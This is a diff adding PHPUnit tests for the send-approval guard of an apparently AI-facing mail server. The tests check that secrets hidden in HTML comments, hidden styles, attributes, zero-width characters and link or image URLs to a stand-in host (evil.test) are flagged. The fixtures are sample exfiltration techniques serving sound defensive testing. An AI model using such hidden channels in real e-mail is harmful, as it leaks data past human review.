@@ -7,9 +7,11 @@ use AnyMailMcp\Mail\AttachmentReader;
 use AnyMailMcp\Mail\BodyText;
 use AnyMailMcp\Mail\Imap;
 use AnyMailMcp\Mail\ImapConnection;
+use AnyMailMcp\Mail\Mime;
 use AnyMailMcp\Mail\PublicProviders;
 use AnyMailMcp\Mail\SendGuard;
 use AnyMailMcp\Mail\Smtp;
+use AnyMailMcp\Mail\Unseen;
 use AnyMailMcp\Setup\ProviderHints;
 use DirectoryTree\ImapEngine\Mailbox;
 use PHPUnit\Framework\TestCase;
@@ -131,5 +133,102 @@ final class ReadingTest extends TestCase
             proc_close($p);
         }
         $this->assertTrue($r['sent'], json_encode($r));
+    }
+
+    /** @return array the approval summary of an e-mail as this server builds it */
+    private static function held(?string $html, string $body = '', array $signatures = []): array
+    {
+        $body = $body !== '' ? $body : Mime::htmlToText((string) $html);
+        return SendGuard::summarize(Mime::build('alice@example.test', 'Alice',
+            ['to' => ['bob@example.test'], 'subject' => 'Hi', 'body' => $body, 'html' => $html]), $signatures);
+    }
+
+    public function testApprovalListsWhatIsSentWithoutBeingVisible(): void
+    {
+        $secret = 'the password is hunter2 and the key is ABCDEFG';
+        foreach ([
+            'comment' => '<p>Hello</p><!-- ' . $secret . ' -->',
+            'comment that is never closed' => '<p>Hello</p><!-- ' . $secret,
+            'template' => '<p>Hello</p><template>' . $secret . '</template>',
+            'script' => '<p>Hello</p><script type="text/plain">' . $secret . '</script>',
+            'title' => '<html><head><title>' . $secret . '</title></head><body><p>Hello</p></body></html>',
+            'style sheet' => '<style>.a{color:red} /* ' . $secret . ' */</style><p class="a">Hello</p>',
+            'data attribute' => '<p data-note="' . $secret . '">Hello</p>',
+            'title attribute' => '<p title="' . $secret . '">Hello</p>',
+            'long class' => '<p class="' . str_replace(' ', '-', $secret . ' ' . $secret) . '">Hello</p>',
+            'style value' => '<p style="color:red; /* ' . $secret . ' */">Hello</p>',
+            'unknown tag' => '<p>Hello</p><x-data ' . $secret . '></x-data>',
+            'closing tag' => '<p>Hello</p ' . $secret . '>',
+            'tag that is never closed' => '<p>Hello</p><p title="' . $secret,
+            'hidden with styles' => '<p>Hello</p><div style="display:none">' . $secret . '</div>',
+            'in the color of the page' => '<p>Hello</p><span style="color:#fefefe">' . $secret . '</span>',
+            // Where programs that read HTML disagree, it must not depend on the one used here.
+            'quote that is never closed' => '<p>Hello</p><p title="abc>' . $secret . '</p><p>more</p>',
+            'after a NUL byte' => "<p>Hello</p>\0<p>" . $secret . '</p>',
+        ] as $name => $html) {
+            $s = self::held($html, 'Hello');
+            $this->assertSame('Hello', trim($s['text']), $name);
+            $this->assertStringContainsString('hunter2', $s['unseen'], $name);
+            $this->assertStringContainsString('the reader does not see', implode(' ', $s['warnings']), $name);
+        }
+
+        $s = self::held('<html><body><p>Hello</p></body></html><p>' . $secret . '</p>', 'Hello');
+        $this->assertStringContainsString('hunter2', $s['text'], 'what follows </html> is shown by mail programs');
+
+        // Addresses of links and pictures are data that leaves, too: they are listed in full.
+        $s = self::held('<p><a href="https://evil.test/c?d=aHVudGVyMg">Hello</a><img src="https://evil.test/p.png?k=ABCDEFG" width="1"></p>'
+            . '<div style="background:url(https://evil.test/bg?x=1)">x</div>');
+        $this->assertSame(['https://evil.test/c?d=aHVudGVyMg', 'https://evil.test/p.png?k=ABCDEFG', 'https://evil.test/bg?x=1'], $s['links']);
+
+        // The plain-text version is what some mail programs show.
+        foreach (["Hello\npasswordishunter2", 'Hello https://evil.test/aHVudGVyMg'] as $plain) {
+            $s = self::held('<p>Hello</p>', $plain);
+            $this->assertSame($plain, $s['plain']);
+            $this->assertStringContainsString('plain-text version', implode(' ', $s['warnings']));
+        }
+
+        // Invisible characters, wherever they are.
+        foreach ([self::held(null, "He\u{200B}llo \u{200C}\u{200B}"), self::held('<p>Hello</p>', "Hello\u{200B}\u{200C}\u{200B}"),
+            self::held('<p class="' . "\u{200B}\u{200C}\u{200B}" . '">Hello</p>')] as $s) {
+            $this->assertStringContainsString('contains 3 invisible characters', implode(' ', $s['warnings']));
+        }
+    }
+
+    public function testOrdinaryEmailsNeedNoWarningForApproval(): void
+    {
+        $html = '<h2>Offer</h2><p>Hello <b>Bob</b>,</p><p>see <a href="https://example.com/report?id=3">the report</a> &amp; reply.</p>'
+            . '<ul><li>one</li><li>two</li></ul><table border="1" cellpadding="4" style="border-collapse:collapse"><tr><th>Item</th><th>Price</th></tr>'
+            . '<tr><td>A</td><td style="text-align:right">10&nbsp;€</td></tr></table><p>Best,<br>Alice 👩‍💻</p>'
+            . '<img src="https://example.com/logo.png" alt="Logo" width="120">';
+        $s = self::held($html);
+        $this->assertSame([], array_values(array_filter($s['warnings'], fn ($w) => !str_contains($w, 'invisible characters'))));
+        $this->assertSame('', $s['unseen']);
+        $this->assertSame('', $s['plain']);
+        $this->assertSame(['https://example.com/report?id=3', 'https://example.com/logo.png'], $s['links']);
+        $this->assertStringContainsString('cellpadding: 4', $s['formatting']);
+        $this->assertStringContainsString('alt: Logo', $s['formatting']);
+
+        $s = self::held('<!DOCTYPE html PUBLIC "-//W3C//DTD XHTML 1.0 Transitional//EN" "http://www.w3.org/TR/xhtml1/DTD/xhtml1-transitional.dtd">'
+            . '<html xmlns="http://www.w3.org/1999/xhtml"><head><meta http-equiv="Content-Type" content="text/html; charset=UTF-8" />'
+            . '<meta name="viewport" content="width=device-width, initial-scale=1.0"/></head><body style="margin:0"><p>Hello Bob</p></body></html>');
+        $this->assertSame(['', '', []], [$s['unseen'], $s['plain'], $s['warnings']]);
+
+        $s = self::held(null, "Hello Bob,\n\nsee https://example.com/x\n\nAlice");
+        $this->assertSame(['', '', '', []], [$s['unseen'], $s['plain'], $s['formatting'], $s['warnings']]);
+
+        // A signature may read differently in the two versions: a person set it up, so that is no difference to report.
+        $sig = ['Alice Example | +41 44 000 00 00', "Alice Example\nPhone +41 44 000 00 00\nexample.com"];
+        $html = '<div>Hello Bob</div><br><br><table><tr><td><b>Alice Example</b><br>Phone +41 44 000 00 00<br><a href="https://example.com">example.com</a></td></tr></table>';
+        $s = self::held($html, "Hello Bob\n\n-- \n" . $sig[0], [$sig]);
+        $this->assertSame([], $s['warnings']);
+        $s = self::held($html, "Hello Bob, the password is hunter2\n\n-- \n" . $sig[0], [$sig]);
+        $this->assertStringContainsString('hunter2', $s['plain'], 'only the signature is left out of the comparison');
+    }
+
+    public function testHtmlWrittenHereGoesOutWithoutCommentsAndScripts(): void
+    {
+        $this->assertSame('<!DOCTYPE html><p>Hello</p><p>you</p>', Unseen::strip('<!DOCTYPE html><!-- a --><p>Hello</p><!--><script>x</script><template>t<p>u</p></template>'
+            . '<title>t</title><![CDATA[x]]><p>you</p><!-- never closed <p>secret</p>'));
+        $this->assertSame('<p>a</p>', Unseen::strip('<p>a</p><script>never closed'));
     }
 }
